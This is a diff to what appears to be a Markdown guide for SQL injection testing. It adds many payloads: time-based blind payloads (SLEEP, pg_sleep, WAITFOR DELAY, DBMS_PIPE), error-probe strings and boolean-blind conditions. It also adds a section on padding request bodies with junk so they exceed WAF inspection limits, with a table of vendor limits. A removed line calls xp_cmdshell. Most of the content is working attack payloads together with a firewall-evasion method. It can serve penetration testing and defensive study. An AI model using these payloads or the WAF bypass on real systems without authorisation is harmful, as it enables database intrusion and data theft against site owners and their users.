@@ -114,10 +114,11 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
    - If responses differ → likely injectable
 
 6. **Test time-based blind** — When no visible difference exists:
-   - MySQL: `param=1 AND SLEEP(5)`
-   - PostgreSQL: `param=1; SELECT pg_sleep(5)--`
-   - MSSQL: `param=1; WAITFOR DELAY '0:0:5'--`
-   - Measure response time delta > 5 seconds = confirmed
+   - MySQL: `param=' and (select * from (select(sleep(10)))a)--+`
+   - PostgreSQL: `param=') OR 11=(SELECT 11 FROM PG_SLEEP(10))--+`
+   - MSSQL: `param=1; WAITFOR DELAY '00:00:10'--`
+   - ORACLE: `param=1' and 1=DBMS_PIPE.RECEIVE_MESSAGE(1,10)--`
+   - Measure response time delta > 9 seconds = confirmed
 
 7. **For NoSQL (MongoDB)** — Test object injection via JSON body and PHP-style array params:
    - Replace string value with `{"$gt": ""}` in JSON
@@ -142,19 +143,30 @@ axios.get('/report?from=' + startDate + '&to=' + endDate)
 '
 ''
 `
+"
+")
 ')
 "))
+1)
+'OR' '='
 ' OR '1'='1
 ' OR 1=1--
 " OR 1=1--
 ' OR 1=1#
 admin'--
+;
+--
+-- -
 ```
 
 **Boolean-Based Blind:**
 ```sql
 ' AND 1=1--   (true condition)
 ' AND 1=2--   (false condition)
+' AND 'a'='a   (true condition)
+' AND 'b'='c   (false condition)
+-1' OR 3*2*0=6 AND 00010=00010 --   (false condition)
+-1' OR 3*2*1=6 AND 00010=00010 --   (true condition)
 ' AND SUBSTRING(version(),1,1)='5'--
 1 AND (SELECT COUNT(*) FROM users) > 0--
 ```
@@ -164,17 +176,35 @@ admin'--
 -- MySQL
 ' AND SLEEP(5)--
 1; SELECT SLEEP(5)--
+'%2b(select*from(select(sleep(10)))a)%2b'
+1 AND (SELECT 3105 FROM (SELECT(SLEEP(10)))VNHS)
+' AND (SELECT 6954 FROM (SELECT(SLEEP(5)))HRye)-- ArEV
+' and (select * from (select(sleep(10)))a)--+
 
 -- PostgreSQL  
 '; SELECT pg_sleep(5)--
+x'||pg_sleep(10)--
+a') OR 11=(SELECT 11 FROM PG_SLEEP(6))--
+a' OR 4662=(SELECT 4662 FROM PG_SLEEP(5))-- LfDx
+a' AND 1407=(SELECT 1407 FROM PG_SLEEP(5))-- VGRB
 1 AND (SELECT 1 FROM pg_sleep(5))--
 
 -- MSSQL
-'; WAITFOR DELAY '0:0:5'--
-1; EXEC xp_cmdshell('ping -n 5 127.0.0.1')--
+'; WAITFOR DELAY '00:00:15'-- 
+; WAITFOR DELAY '00:00:15'-- 
+";WAITFOR DELAY '00:00:15'--
+' waitfor delay '00:00:10'-- 
+');WAITFOR DELAY '00:00:15'-- 
+");WAITFOR DELAY '00:00:15'--
+);WAITFOR DELAY '00:00:15'--
+;' WAITFOR DELAY '00:00:15'-- -
 
 -- SQLite
 ' AND (SELECT LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(300000000/2)))))==1--
+
+-- ORACLE
+AND [RANDNUM]=DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) 
+' and 1=DBMS_PIPE.RECEIVE_MESSAGE(1,10)--
 ```
 
 **UNION-Based (enumerate columns first):**
@@ -296,6 +326,34 @@ URL encode: %27 = '  %20 = space  %23 = #
 Double URL encode: %2527 = %27 = '
 Unicode: ʼ (U+02BC) as quote substitute
 HTML entity (in reflected contexts): &#39;
+```
+
+*Junk-padding to overflow WAF body-inspection limit:*
+```
+Most WAFs only inspect the first N kilobytes of a request body (cost/latency limit).
+Prepend enough junk data **before** your payload to push the SQLi past that window —
+the WAF sees only the junk, the backend still parses the whole body. Works on any
+request with a body (POST/PUT/PATCH).
+
+
+JSON  → insert a junk key:      {"_pad":"AAAA…(≥limit)","uid":"1' AND SLEEP(5)-- -"}
+Form  → insert a junk param:    _pad=AAAA…(≥limit)&uid=1' AND SLEEP(5)-- -
+XML   → insert a junk comment:  <!-- AAAA…(≥limit) --><uid>1' AND SLEEP(5)-- -</uid>
+
+
+Known body-inspection limits (pad to exceed the target's WAF):
+- AWS WAF .......... 8 KB (up to 64 KB)
+- Cloud Armor (GCP)  8 KB (up to 128 KB)
+- Akamai ........... 8 KB – 128 KB
+- Cloudflare ....... 128 KB ruleset (up to 500 MB enterprise)
+- Azure WAF ........ 128 KB
+- Barracuda ........ 64 KB
+- Sucuri / Palo Alto 10 MB
+- F5 BIG-IP WAAP ... 20 MB (configurable)
+- Fortiweb ......... 100 MB
+- Radware AppWall .. up to 1 GB
+
+#Ref: https://github.com/assetnote/nowafpls
 ```
 
 *Operator substitution:*
